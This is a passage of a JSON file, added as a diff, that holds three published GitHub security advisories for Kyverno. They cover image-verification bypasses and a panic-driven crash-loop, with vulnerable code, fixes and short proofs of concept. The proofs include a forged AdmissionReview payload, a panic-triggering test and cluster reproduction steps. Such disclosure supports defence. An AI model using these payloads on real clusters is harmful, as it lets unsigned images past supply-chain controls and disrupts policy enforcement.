@@ -1,0 +1,865 @@
+[
+    {
+        "ghsa_id":  "GHSA-h3pm-q9ww-f439",
+        "cve_id":  null,
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-h3pm-q9ww-f439",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-h3pm-q9ww-f439",
+        "summary":  "Kyverno ClusterPolicy image verification bypass via forged annotation",
+        "description":  "### Summary\r\n\r\nKyverno\u0027s ClusterPolicy image verification relies on a `kyverno.io/verify-images-scoped` annotation to pass verification results from the mutating webhook to the validating webhook. This annotation can be forged by the resource submitter. When the mutating webhook does not set the annotation (no attestors in policy, or webhook skipped), the forged annotation is trusted by the validating webhook, allowing unsigned images to be admitted.\r\n\r\n### Details\r\n\r\nThe fix for CVE-2023-47630 added a `Required` field (default `true`) to `ImageVerification`. The validating webhook (`validate_image.go`) calls `IsImageVerifiedForPolicy` which reads the `kyverno.io/verify-images-scoped` annotation from the resource to determine if the image was verified by the mutating webhook.\r\n\r\nHowever, this annotation can be forged by the resource submitter ÔÇö Kubernetes does not restrict users from setting `kyverno.io/`-prefixed annotations, and Kyverno does not strip user-provided annotations in the validating webhook.\r\n\r\nWhen the mutating webhook does not set the annotation:\r\n\r\n1. **No attestors/attestations in policy**: `verifyImage()` returns `nil` (line 158-160 of `imageverifier.go`), `addImageVerificationMetadata` is not called (line 130-135), and no annotation patch is generated.\r\n2. **Mutating webhook skipped**: With `failurePolicy: Ignore`, if the mutating webhook times out or errors, the request continues to the validating webhook without the annotation being set.\r\n\r\nIn both cases, the user\u0027s forged annotation remains, and the validating webhook trusts it.\r\n\r\nThe ivpol (CEL ImageValidatingPolicy) path was fixed for this exact issue (issue #16336) by re-verifying images in the validating webhook instead of trusting annotations. The ClusterPolicy path was not fixed.\r\n\r\n### Vulnerable code\r\n\r\n`src/pkg/engine/handlers/validation/validate_image.go:128-148`:\r\n\r\n```go\r\nfunc validateImage(ctx engineapi.PolicyContext, rule string, imageVerify *kyvernov1.ImageVerification, imageInfo apiutils.ImageInfo, log logr.Logger) (engineapi.ImageVerificationMetadataStatus, error) {\r\n\tvar verified engineapi.ImageVerificationMetadataStatus\r\n\tvar err error\r\n\timage := imageInfo.String()\r\n\tif imageVerify.VerifyDigest \u0026\u0026 imageInfo.Digest == \"\" {\r\n\t\tlog.V(2).Info(\"missing digest\", \"image\", imageInfo.String())\r\n\t\treturn engineapi.ImageVerificationFail, fmt.Errorf(\"missing digest for %s\", image)\r\n\t}\r\n\tnewResource := ctx.NewResource()\r\n\tif imageVerify.Required \u0026\u0026 newResource.Object != nil {\r\n\t\tpolicy := ctx.Policy()\r\n\t\tverified, err = engineutils.IsImageVerifiedForPolicy(newResource, policy.GetNamespace(), policy.GetName(), rule, image, log)\r\n\t\tif err != nil {\r\n\t\t\treturn engineapi.ImageVerificationFail, err\r\n\t\t}\r\n\t\tif verified == engineapi.ImageVerificationFail {\r\n\t\t\treturn engineapi.ImageVerificationFail, fmt.Errorf(\"unverified image %s\", image)\r\n\t\t}\r\n\t}\r\n\treturn verified, nil\r\n}\r\n```\r\n\r\n`src/pkg/engine/utils/image.go:72-86`:\r\n\r\n```go\r\nfunc IsImageVerifiedForPolicy(resource unstructured.Unstructured, namespace, policy, rule, image string, log logr.Logger) (engineapi.ImageVerificationMetadataStatus, error) {\r\n\tif resource.Object == nil {\r\n\t\treturn engineapi.ImageVerificationFail, fmt.Errorf(\"nil resource\")\r\n\t}\r\n\tdata, ok := resource.GetAnnotations()[kyverno.AnnotationImageVerifyScoped]\r\n\tif !ok {\r\n\t\treturn engineapi.ImageVerificationFail, nil\r\n\t}\r\n\tivm, err := engineapi.ParseImageMetadata(data)\r\n\tif err != nil {\r\n\t\tlog.Error(err, \"failed to parse scoped image verification metadata\", \"data\", data)\r\n\t\treturn engineapi.ImageVerificationFail, fmt.Errorf(\"failed to parse scoped image metadata: %w\", err)\r\n\t}\r\n\treturn ivm.ScopedImageVerificationStatus(namespace, policy, rule, image), nil\r\n}\r\n```\r\n\r\n`src/pkg/engine/internal/imageverifier.go:152-160` (no annotation set when no attestors):\r\n\r\n```go\r\nfunc (iv *imageVerifier) verifyImage(\r\n\tctx context.Context,\r\n\timageVerify kyvernov1.ImageVerification,\r\n\timageInfo apiutils.ImageInfo,\r\n\tcfg config.Configuration,\r\n) (*engineapi.RuleResponse, string) {\r\n\tif len(imageVerify.Attestors) \u003c= 0 \u0026\u0026 len(imageVerify.Attestations) \u003c= 0 {\r\n\t\treturn nil, \"\"\r\n\t}\r\n\t// ...\r\n}\r\n```\r\n\r\n### PoC\r\n\r\n```http\r\nPOST /validate/ignore HTTP/1.1\r\nContent-Type: application/json\r\n\r\n{\"apiVersion\":\"admission.k8s.io/v1\",\"kind\":\"AdmissionReview\",\"request\":{\"uid\":\"bypass\",\"kind\":{\"group\":\"\",\"version\":\"v1\",\"kind\":\"Pod\"},\"resource\":{\"group\":\"\",\"version\":\"v1\",\"resource\":\"pods\"},\"name\":\"test-pod\",\"namespace\":\"default\",\"operation\":\"CREATE\",\"userInfo\":{\"username\":\"attacker\"},\"object\":{\"apiVersion\":\"v1\",\"kind\":\"Pod\",\"metadata\":{\"name\":\"test-pod\",\"namespace\":\"default\",\"annotations\":{\"kyverno.io/verify-images-scoped\":\"\u003cFORGED_ANNOTATION\u003e\"}},\"spec\":{\"containers\":[{\"name\":\"app\",\"image\":\"docker.io/library/nginx@sha256:0000000000000000000000000000000000000000000000000000000000000000\"}]}}}}\r\n```\r\n\r\nWhere `\u003cFORGED_ANNOTATION\u003e` is:\r\n\r\n```json\r\n{\"version\":1,\"policies\":{\"/require-verified-images\":{\"verify-images\":{\"docker.io/library/nginx@sha256:0000000000000000000000000000000000000000000000000000000000000000\":\"pass\"}}}}\r\n```\r\n\r\nPrerequisite: A ClusterPolicy `require-verified-images` with `verifyImages` (imageReferences set, no attestors, `required` defaults to `true`) must exist in Kyverno\u0027s cache.\r\n\r\n### Impact\r\n\r\nAn attacker with namespace-level Pod creation permissions can bypass image verification policies and use unsigned/insecure images. The attacker pre-sets the `kyverno.io/verify-images-scoped` annotation on their Pod resource with a forged \"pass\" status. When the mutating webhook does not set the annotation (no attestors in policy, or webhook skipped with `failurePolicy: Ignore`), the validating webhook trusts the forged annotation and admits the unsigned image.",
+        "severity":  "high",
+        "author":  null,
+        "publisher":  {
+                          "login":  "JimBugwadia",
+                          "id":  5489990,
+                          "node_id":  "MDQ6VXNlcjU0ODk5OTA=",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/5489990?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/JimBugwadia",
+                          "html_url":  "https://github.com/JimBugwadia",
+                          "followers_url":  "https://api.github.com/users/JimBugwadia/followers",
+                          "following_url":  "https://api.github.com/users/JimBugwadia/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/JimBugwadia/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/JimBugwadia/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/JimBugwadia/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/JimBugwadia/orgs",
+                          "repos_url":  "https://api.github.com/users/JimBugwadia/repos",
+                          "events_url":  "https://api.github.com/users/JimBugwadia/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/JimBugwadia/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-h3pm-q9ww-f439",
+                                "type":  "GHSA"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2026-10-21T15:42:47Z",
+        "published_at":  "2026-10-21T15:42:47Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "go",
+                                                    "name":  "github.com/kyverno/kyverno"
+                                                },
+                                    "vulnerable_version_range":  "\u003c=1.19.1",
+                                    "patched_versions":  "1.19.2",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:N/I:H/A:N",
+                                                "score":  7.7
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+                     {
+                         "cwe_id":  "CWE-345",
+                         "name":  "Insufficient Verification of Data Authenticity"
+                     }
+                 ],
+        "cwe_ids":  [
+                        "CWE-345"
+                    ],
+        "credits":  [
+                        {
+                            "login":  "1diot9",
+                            "type":  "reporter"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "1diot9",
+                                                  "id":  181919166,
+                                                  "node_id":  "U_kgDOCtfdvg",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/181919166?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/1diot9",
+                                                  "html_url":  "https://github.com/1diot9",
+                                                  "followers_url":  "https://api.github.com/users/1diot9/followers",
+                                                  "following_url":  "https://api.github.com/users/1diot9/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/1diot9/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/1diot9/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/1diot9/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/1diot9/orgs",
+                                                  "repos_url":  "https://api.github.com/users/1diot9/repos",
+                                                  "events_url":  "https://api.github.com/users/1diot9/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/1diot9/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  1,
+        "cvss":  {
+                     "vector_string":  "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:N/I:H/A:N",
+                     "score":  7.7
+                 }
+    },
+    {
+        "ghsa_id":  "GHSA-24cc-9745-hxfc",
+        "cve_id":  null,
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-24cc-9745-hxfc",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-24cc-9745-hxfc",
+        "summary":  "Remote panic in image-attestation parsing leads to image-verification bypass and reports-controller crash-loop",
+        "description":  "### Summary\r\nAn unchecked type assertion in the image-verification engine allows an attacker who controls a container image (or its OCI referrers) to crash the Kyverno policy engine with a Go panic. In the admission path this turns image verification into a **silent bypass** for any policy using `failurePolicy: Ignore`; in the reports-controller it produces a **persistent crash-loop (denial of service)** that lasts as long as the malicious image remains referenced in the cluster. No signing key or authentication is required.\r\n\r\n### Details\r\n`buildStatementMap` asserts that the `type` field of every attestation statement is a string, without checking the assertion:\r\n\r\n`pkg/engine/internal/utils.go:101`\r\n```go\r\nfunc buildStatementMap(statements []map[string]any) (map[string][]map[string]any, []string) {\r\n\tresults := map[string][]map[string]any{}\r\n\tpredicateTypes := make([]string, 0, len(statements))\r\n\tfor _, s := range statements {\r\n\t\tpredicateType := s[\"type\"].(string)   // \u003c-- panics if \"type\" is not a string\r\n\t\t...\r\n\t}\r\n}\r\n```\r\n\r\nThe `statements` slice is built directly from the **raw OCI manifest JSON of a referrer** in the Notary verifier. The manifest content is fully attacker-controlled, and the only guard is a `nil` check ÔÇö not a type check:\r\n\r\n`pkg/image/verifiers/cpol/notary/notary.go:341`\r\n```go\r\ndata := make(map[string]interface{})\r\nif err := json.Unmarshal(manifestBytes, \u0026data); err != nil { // attacker-controlled manifest\r\n\treturn nil, err\r\n}\r\nif data[\"type\"] == nil {          // only guards nil, not the type\r\n\tdata[\"type\"] = desc.ArtifactType\r\n}\r\nif data[\"predicate\"] == nil {\r\n\tdata[\"predicate\"] = predicate\r\n}\r\nreturn data, nil\r\n```\r\n\r\nA manifest whose `type` field is a JSON number, object, array or boolean (e.g. `\"type\": 1337`) passes the `nil` guard and later panics the assertion in `buildStatementMap`.\r\n\r\n**Reachability without any signing key.** When a `verifyImages` rule declares attestations but no attestor certificate, signature verification is skipped entirely:\r\n\r\n`pkg/image/verifiers/cpol/notary/notary.go:207`\r\n```go\r\nfunc verifyAttestators(ctx context.Context, v *notaryVerifier, ref name.Reference, opts verifiers.Options, desc v1.Descriptor) (ocispec.Descriptor, error) {\r\n\tif opts.Cert == \"\" \u0026\u0026 opts.CertChain == \"\" {\r\n\t\t// skips the checks when no attestor is provided\r\n\t\t...\r\n\t\treturn v1Desc, nil\r\n\t}\r\n\t...\r\n}\r\n```\r\n\r\nand `imageVerifier.verifyAttestations` injects an empty attestor set for attestations that declare none:\r\n\r\n`pkg/engine/internal/imageverifier.go:252`\r\n```go\r\nif len(attestation.Attestors) == 0 {\r\n\t// add an empty attestor to allow fetching and checking attestations\r\n\tattestation.Attestors = []kyvernov1.AttestorSet{{Entries: []kyvernov1.Attestor{{}}}}\r\n}\r\n```\r\n\r\nThe extracted statements then flow into `verifyAttestation` ÔåÆ `buildStatementMap`:\r\n\r\n`pkg/engine/internal/imageverifier.go:560`\r\n```go\r\nfunc (iv *imageVerifier) verifyAttestation(statements []map[string]any, attestation kyvernov1.Attestation, imageInfo apiutils.ImageInfo) error {\r\n\t...\r\n\tstatementsByPredicate, types := buildStatementMap(statements)  // panics here\r\n```\r\n\r\n**Consequences of the panic.**\r\n- Admission webhook: `net/http` recovers the panic, so the API server observes a webhook error. For any policy with `failurePolicy: Ignore` (a common recommendation to avoid blocking the cluster), the request is admitted **without image verification** ÔÇö a policy bypass.\r\n- Reports controller: `validateImages` runs inside a workqueue worker (`pkg/controllers/report/utils/scanner.go:367` ÔåÆ `VerifyAndPatchImages`). Workers run under `wait.UntilWithContext` with `defer runtime.HandleCrash()` (`pkg/utils/controller/run.go:24,35`). By default `runtime.HandleCrash` re-panics, terminating the process. Because the offending image stays in the cluster, the controller **crash-loops indefinitely**, halting background policy reporting.\r\n\r\n### PoC\r\nThe panic is confirmed directly with a unit-style reproducer that feeds `buildStatementMap` the exact map shape produced from a crafted referrer manifest:\r\n\r\n```go\r\n// pkg/engine/internal/zz_poc_test.go\r\npackage internal\r\n\r\nimport \"testing\"\r\n\r\nfunc TestPoCBuildStatementMapPanic(t *testing.T) {\r\n\tstatements := []map[string]any{\r\n\t\t{\"type\": float64(1337), \"predicate\": map[string]any{}},\r\n\t}\r\n\t_, _ = buildStatementMap(statements)\r\n}\r\n```\r\n\r\nRun:\r\n```\r\ngo test ./pkg/engine/internal/ -run TestPoCBuildStatementMapPanic -v\r\n```\r\n\r\nObserved output:\r\n```\r\n--- FAIL: TestPoCBuildStatementMapPanic (0.00s)\r\npanic: interface conversion: interface {} is float64, not string [recovered, repanicked]\r\n\t.../pkg/engine/internal/utils.go:105\r\n\t.../pkg/engine/internal.TestPoCBuildStatementMapPanic\r\n```\r\n\r\n**End-to-end reproduction:**\r\n1. Deploy Kyverno with a `verifyImages` (Notary type) rule that specifies attestations with no attestor certificate, matching an attacker-controlled image, e.g. `registry.example.com/app:latest`.\r\n2. Push an artifact referrer to that image whose OCI manifest contains a non-string `type` value, for example a manifest with `\"artifactType\"`/top-level `\"type\": 1337`.\r\n3. Create a Pod referencing the image. The engine fetches the referrer, extracts the manifest into `data`, and panics on `s[\"type\"].(string)`.\r\n4. Observe the reports-controller pod entering `CrashLoopBackOff`, and (with `failurePolicy: Ignore`) the Pod admitted without verification.\r\n\r\n### Impact\r\n- Type: unchecked type assertion ÔåÆ reachable panic (CWE-704 / CWE-248), leading to Denial of Service and security-control bypass.\r\n- Who is impacted: any cluster running image-verification policies. The trigger is an attacker-controlled image/referrer, so the attacker needs only the ability to have such an image referenced (e.g. push to a registry the policy inspects, or create a workload that pulls it). No cluster credentials and no signing key are required.\r\n- Severity: High.\r\n\r\n### Remediation\r\nUse the comma-ok form and skip malformed statements; normalize `type` to a string in `extractStatement` instead of trusting registry JSON:\r\n```go\r\npredicateType, ok := s[\"type\"].(string)\r\nif !ok {\r\n\tcontinue\r\n}\r\n```",
+        "severity":  "high",
+        "author":  null,
+        "publisher":  {
+                          "login":  "JimBugwadia",
+                          "id":  5489990,
+                          "node_id":  "MDQ6VXNlcjU0ODk5OTA=",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/5489990?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/JimBugwadia",
+                          "html_url":  "https://github.com/JimBugwadia",
+                          "followers_url":  "https://api.github.com/users/JimBugwadia/followers",
+                          "following_url":  "https://api.github.com/users/JimBugwadia/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/JimBugwadia/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/JimBugwadia/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/JimBugwadia/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/JimBugwadia/orgs",
+                          "repos_url":  "https://api.github.com/users/JimBugwadia/repos",
+                          "events_url":  "https://api.github.com/users/JimBugwadia/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/JimBugwadia/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-24cc-9745-hxfc",
+                                "type":  "GHSA"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2026-10-21T15:56:43Z",
+        "published_at":  "2026-10-21T15:56:43Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "go",
+                                                    "name":  "github.com/kyverno/kyverno"
+                                                },
+                                    "vulnerable_version_range":  "\u003c 1.18.2",
+                                    "patched_versions":  "1.19.2",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+                     {
+                         "cwe_id":  "CWE-248",
+                         "name":  "Uncaught Exception"
+                     },
+                     {
+                         "cwe_id":  "CWE-704",
+                         "name":  "Incorrect Type Conversion or Cast"
+                     }
+                 ],
+        "cwe_ids":  [
+                        "CWE-248",
+                        "CWE-704"
+                    ],
+        "credits":  [
+                        {
+                            "login":  "r0binak",
+                            "type":  "reporter"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "r0binak",
+                                                  "id":  80983900,
+                                                  "node_id":  "MDQ6VXNlcjgwOTgzOTAw",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/80983900?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/r0binak",
+                                                  "html_url":  "https://github.com/r0binak",
+                                                  "followers_url":  "https://api.github.com/users/r0binak/followers",
+                                                  "following_url":  "https://api.github.com/users/r0binak/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/r0binak/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/r0binak/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/r0binak/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/r0binak/orgs",
+                                                  "repos_url":  "https://api.github.com/users/r0binak/repos",
+                                                  "events_url":  "https://api.github.com/users/r0binak/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/r0binak/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  3,
+        "cvss":  {
+                     "vector_string":  null,
+                     "score":  null
+                 }
+    },
+    {
+        "ghsa_id":  "GHSA-5cjf-wwfg-pj4c",
+        "cve_id":  null,
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-5cjf-wwfg-pj4c",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-5cjf-wwfg-pj4c",
+        "summary":  "ImageValidatingPolicy exceptions ignore PolicyException.spec.images/allowedValues, fully bypassing image signature verification instead of partially exempting",
+        "description":  "## Summary\r\n\r\n`ImageValidatingPolicy` (`policies.kyverno.io/v1beta1`) never reads `PolicyException.spec.images` / `spec.allowedValues`. Any `PolicyException` whose `policyRefs` + `matchConditions` match a resource causes the *entire* resource to skip image verification, regardless of what the exception\u0027s `images`/`allowedValues` field says. An admin who writes an exception intending to exempt one specific image ends up exempting every image on the matched resource(s) from signature verification.\r\n\r\nThis breaks the documented, cross-policy-type contract of the same `PolicyExceptionSpec.Images` field: `ValidatingPolicy`/`GeneratingPolicy`/`MutatingPolicy` already treat it as a partial exemption (only listed images/values are allowed; see `pkg/cel/policies/{vpol,gpol,mpol}/compiler/policy.go`, fixed by PR #16060 for issue #16053). `ImageValidatingPolicy` does not follow that same contract.\r\n\r\nAlready privately reported via kyverno-security@googlegroups.com on 2026-07-30; filing this GitHub report as a second, redundant record on the documented private-vulnerability-reporting channel.\r\n\r\n## Root cause\r\n\r\n`pkg/image/verification/evaluator/compiler.go`, `compilerImpl.Compile` (~lines 151-179): when building `compiledExceptions` from the `[]*policiesv1beta1.PolicyException` passed in, only `polex.Spec.MatchConditions` is compiled and stored (`engine.Exception{Exception: polex, MatchConditions: polexMatchConditions}`). `polex.Spec.Images` / `polex.Spec.AllowedValues` are never read.\r\n\r\n`pkg/image/verification/evaluator/policy.go` (~lines 73-100): at evaluation time, for each compiled exception whose `MatchConditions` evaluate true (or are absent, meaning \"matches everything the policy itself matches\"), the exception is added to `matchedExceptions`; if `len(matchedExceptions) \u003e 0`, the function returns immediately with `\u0026EvaluationResult{Exceptions: matchedExceptions}` ÔÇö skipping all `validations` (the actual signature-verification CEL expressions) for the whole resource. There is no per-image filtering against `Images`/`AllowedValues` anywhere in this path.\r\n\r\n## Proof of Concept #1: unit test (fail-before / pass-after)\r\n\r\nAdded `Test_Eval_ImageScopedException_DoesNotExemptOtherImages` in `pkg/image/verification/evaluator/exception_scope_test.go`:\r\n\r\n1. A policy denies any image equal to a \"malicious\" image reference.\r\n2. Baseline (no exception): the malicious image is denied, as expected.\r\n3. A `PolicyException` is created with `spec.images: [\u003ctrusted image only\u003e]` and no `matchConditions` (mirroring an admin intentionally scoping the exception down to one image rather than one resource).\r\n4. Evaluate the same resource, which carries BOTH the trusted image and the unrelated malicious image, with the exception in play.\r\n\r\nExpected (per the field\u0027s own doc comment and vpol/gpol/mpol parity): the malicious image should still be denied, since it was never listed in `images`.\r\n\r\nActual: `result.Exceptions` is non-empty (full skip) and the malicious image is allowed through unchecked.\r\n\r\n```\r\n=== RUN   Test_Eval_ImageScopedException_DoesNotExemptOtherImages\r\n    exception_scope_test.go:111: BUG: PolicyException scoped to images=[ghcr.io/kyverno/test-verify-image:signed] caused a full skip of policy evaluation (result.Exceptions=[...]), even though the resource also carries an unrelated image (ghcr.io/kyverno/test-verify-image:unsigned) that the exception never listed. ImageValidatingPolicy exceptions ignore the Images/AllowedValues fields entirely and always fully exempt the resource on any MatchConditions match.\r\n--- FAIL: Test_Eval_ImageScopedException_DoesNotExemptOtherImages (2.38s)\r\n```\r\n\r\nAfter a fix that filters `validations` by the actually-verified image being in `Images`/`AllowedValues` (mirroring the vpol/gpol/mpol behavior), the same test passes.\r\n\r\n## Proof of Concept #2: real cluster (not just unit test)\r\n\r\nReproduced against a real Kyverno v1.18.2 (Helm chart 3.8.2) admission controller on k3s v1.35.0+k3s1, `features.policyExceptions.enabled=true`, `features.policyExceptions.namespace=\u0027*\u0027`.\r\n\r\n1. `ImageValidatingPolicy deny-unsigned-images` requires a valid Notary signature for images matching `ghcr.io/kyverno/test-verify-image*`.\r\n2. Baseline: `kubectl apply` of a Pod with only `image: ghcr.io/kyverno/test-verify-image:unsigned` ÔåÆ denied by the admission webhook (`failed to verify image with notary cert`).\r\n3. Create `PolicyException allow-signed-image-only` in namespace `demo-bypass`, with `spec.images: [ghcr.io/kyverno/test-verify-image:signed]` only, and **no `matchConditions`**.\r\n4. `kubectl apply` of a *new* Pod carrying **only** `image: ghcr.io/kyverno/test-verify-image:unsigned` (the `:signed` image is not present anywhere in this Pod) ÔåÆ **accepted** by the webhook.\r\n5. A second Pod carrying both `:signed` and `:unsigned` containers is also accepted.\r\n\r\nStep 4 shows the `images` field on the exception has no effect whatsoever: the unsigned image doesn\u0027t need to be paired with the listed one, it just needs *some* `PolicyException` referencing the policy to match via `policyRefs`/`matchConditions`.\r\n\r\n## Impact\r\n\r\nFull bypass of a documented image signature verification control. An admin (or anyone permitted to author a `PolicyException` under the cluster\u0027s `--exceptionNamespace` configuration) who intends to narrowly exempt one specific trusted image ends up disabling all image verification for every image on every resource the exception\u0027s `matchConditions` reach (which, if unset, is every resource the policy itself matches, cluster-wide). This defeats the supply-chain control `ImageValidatingPolicy` with Notary/Cosign attestors is meant to enforce, allowing unsigned or unapproved images into the cluster.\r\n\r\n## Suggested fix\r\n\r\nMirror the `Images`/`AllowedValues` enforcement already implemented for `ValidatingPolicy`/`GeneratingPolicy`/`MutatingPolicy` (`pkg/cel/policies/{vpol,gpol,mpol}/compiler/policy.go`, PR #16060) in the `ImageValidatingPolicy` evaluator: when a `PolicyException` matches, only skip verification for the images actually listed in `Images`/`AllowedValues`, and continue verifying any image on the resource that isn\u0027t listed.\r\n\r\n## Reporter\r\n\r\nzanarellidev (GitHub). Independent research, no other parties involved.",
+        "severity":  "high",
+        "author":  null,
+        "publisher":  {
+                          "login":  "realshuting",
+                          "id":  25727662,
+                          "node_id":  "MDQ6VXNlcjI1NzI3NjYy",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/25727662?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/realshuting",
+                          "html_url":  "https://github.com/realshuting",
+                          "followers_url":  "https://api.github.com/users/realshuting/followers",
+                          "following_url":  "https://api.github.com/users/realshuting/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/realshuting/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/realshuting/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/realshuting/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/realshuting/orgs",
+                          "repos_url":  "https://api.github.com/users/realshuting/repos",
+                          "events_url":  "https://api.github.com/users/realshuting/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/realshuting/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-5cjf-wwfg-pj4c",
+                                "type":  "GHSA"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2026-09-10T07:39:14Z",
+        "published_at":  "2026-09-10T07:39:13Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "go",
+                                                    "name":  "github.com/kyverno/kyverno"
+                                                },
+                                    "vulnerable_version_range":  "\u003e= 1.14.0, \u003c 1.19.1",
+                                    "patched_versions":  "1.19.1",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:N/I:H/A:N",
+                                                "score":  7.7
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+                     {
+                         "cwe_id":  "CWE-863",
+                         "name":  "Incorrect Authorization"
+                     }
+                 ],
+        "cwe_ids":  [
+                        "CWE-863"
+                    ],
+        "credits":  [
+                        {
+                            "login":  "zanarellidev",
+                            "type":  "reporter"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "zanarellidev",
+                                                  "id":  268068569,
+                                                  "node_id":  "U_kgDOD_pm2Q",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/268068569?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/zanarellidev",
+                                                  "html_url":  "https://github.com/zanarellidev",
+                                                  "followers_url":  "https://api.github.com/users/zanarellidev/followers",
+                                                  "following_url":  "https://api.github.com/users/zanarellidev/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/zanarellidev/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/zanarellidev/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/zanarellidev/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/zanarellidev/orgs",
+                                                  "repos_url":  "https://api.github.com/users/zanarellidev/repos",
+                                                  "events_url":  "https://api.github.com/users/zanarellidev/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/zanarellidev/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  1,
+        "cvss":  {
+                     "vector_string":  "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:N/I:H/A:N",
+                     "score":  7.7
+                 }
